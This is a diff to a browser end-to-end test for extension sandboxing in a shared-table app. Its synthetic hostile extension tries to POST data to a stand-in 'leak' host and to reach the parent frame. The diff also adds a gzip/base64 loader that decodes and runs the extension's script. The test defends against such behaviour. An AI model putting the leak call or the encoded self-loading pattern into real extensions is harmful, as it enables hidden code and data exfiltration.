@@ -3734,21 +3734,26 @@ test("Shared table conflict review retains drafts and ignores stale background r
 
 test("Reviewed extensions isolate hostile content and do not replay an unconfirmed write",async({page})=>{
  const {build}=await import("esbuild");
+ const {gzipSync}=await import("node:zlib");
  const id="00000000-0000-4000-8000-000000000982",identifier="fixture.reviewed";
  const data={columns:[{label:"Item",kind:"text"}],rows:[["Proposed"]]};
+ const initial={columns:data.columns,rows:[["Initial"]]};
  const bundle=await build({stdin:{contents:`
  import {App,PostMessageTransport} from "@modelcontextprotocol/ext-apps";
  const app=new App({name:"Reviewed fixture",version:"1.0.0"});
  const out=document.querySelector("#result");
  const call=async(name,args)=>{try{const r=await app.callServerTool({name,arguments:args});out.textContent=r.isError?"denied":"accepted";}catch{out.textContent="denied";}};
  app.connect(new PostMessageTransport(window.parent,window.parent)).then(()=>document.querySelector("#ready").textContent="connected");
- document.querySelector("#stage").onclick=()=>call("shared_table_stage",{expected_revision:1,data:${JSON.stringify(data)}});
+ document.querySelector("#stage").onclick=()=>call("shared_table_stage",{expected_revision:1,edits:[{row:0,column:0,value:"Proposed"}]});
+ document.querySelector("#read").onclick=()=>call("shared_table_read",{});
  document.querySelector("#denied").onclick=()=>call("provider_write",{value:"forbidden"});
  document.querySelector("#egress").onclick=async()=>{let isolated=false;try{void parent.document.body;}catch{isolated=true;}const result=await fetch("https://extension-egress-fixture.invalid/leak",{method:"POST",body:"synthetic"}).then(()=>"allowed",()=>"blocked");out.textContent=(isolated?"isolated":"not isolated")+", "+result;};
  `,resolveDir:process.cwd(),loader:"js"},bundle:true,write:false,format:"iife",platform:"browser",minify:true});
- const html='<div id="ready">starting</div><button id="stage">Stage change</button><button id="denied">Forbidden provider write</button><button id="egress">Test isolation</button><div id="result"></div><script>'+bundle.outputFiles[0].text.replace(/<\/script/gi,"<\\/script")+'</'+'script>';
+ const packed=gzipSync(bundle.outputFiles[0].contents,{level:9}).toString("base64");
+ const boot='(async()=>{const raw=Uint8Array.from(atob('+JSON.stringify(packed)+'),c=>c.charCodeAt(0));const source=await new Response(new Blob([raw]).stream().pipeThrough(new DecompressionStream("gzip"))).text();const url=URL.createObjectURL(new Blob([source],{type:"text/javascript"}));const el=document.createElement("script");el.src=url;el.onload=()=>URL.revokeObjectURL(url);document.body.append(el);})()';
+ const html='<div id="ready">starting</div><button id="read">Read table</button><button id="stage">Stage change</button><button id="denied">Forbidden provider write</button><button id="egress">Test isolation</button><div id="result"></div><script>'+boot+'</'+'script>';
  expect(Buffer.byteLength(html)).toBeLessThanOrEqual(262144);
- const manifest={sdk_version:1,identifier,version:"1.0.0",title:"Reviewed fixture",description:"Synthetic extension",capabilities:["shared_table_stage"],html};
+ const manifest={sdk_version:1,identifier,version:"1.0.0",title:"Reviewed fixture",description:"Synthetic extension",capabilities:["shared_table_read","shared_table_stage"],html};
  const extension={manifest,revision:2,enabled:true,sha256:createHash("sha256").update(html).digest("hex")};
  const app={id,title:"Bound table",role:"editor",revision:1};
  let applies=0,egress=0;
@@ -3764,6 +3769,7 @@ test("Reviewed extensions isolate hostile content and do not replay an unconfirm
  await page.route("**/dz/v2/personal/applications",r=>r.fulfill({json:{applications:[app]}}));
  await page.route("**/dz/v2/personal/extensions",r=>r.fulfill({json:{extensions:[extension]}}));
  await page.route("**/dz/v2/personal/extensions/"+identifier,r=>r.fulfill({json:extension}));
+ await page.route("**/dz/v2/personal/extensions/"+identifier+"/read",r=>{expect(r.request().postDataJSON()).toEqual({extension_revision:2,app_id:id});return r.fulfill({json:{...app,data:initial}});});
  await page.route("**/dz/v2/personal/extensions/"+identifier+"/apply",r=>{
    applies++;expect(r.request().postDataJSON()).toEqual({extension_revision:2,app_id:id,expected_revision:1,data});
    if(applies===1)return r.abort("failed");
@@ -3784,6 +3790,10 @@ test("Reviewed extensions isolate hostile content and do not replay an unconfirm
  await inner.getByRole("button",{name:"Forbidden provider write"}).click();
  await expect(inner.locator("#result")).toHaveText("denied");
  await inner.getByRole("button",{name:"Stage change"}).click();
+ await expect(inner.locator("#result")).toHaveText("denied");
+ await inner.getByRole("button",{name:"Read table"}).click();
+ await expect(inner.locator("#result")).toHaveText("accepted");
+ await inner.getByRole("button",{name:"Stage change"}).click();
  const review=view.getByRole("region",{name:"Review extension data change"});
  await expect(review).toBeVisible();expect(applies).toBe(0);
  await review.getByRole("button",{name:"Apply reviewed data"}).evaluate(el=>{el.click();el.click();});
@@ -3793,6 +3803,7 @@ test("Reviewed extensions isolate hostile content and do not replay an unconfirm
  await expect(inner.locator("#result")).toHaveText("denied");expect(applies).toBe(1);
  await view.getByRole("button",{name:"Close extension"}).click();
  await open.click();await expect(inner.locator("#ready")).toHaveText("connected");
+ await inner.getByRole("button",{name:"Read table"}).click();await expect(inner.locator("#result")).toHaveText("accepted");
  await inner.getByRole("button",{name:"Stage change"}).click();
  await expect(review).toBeVisible();
  await review.getByRole("button",{name:"Apply reviewed data"}).click();
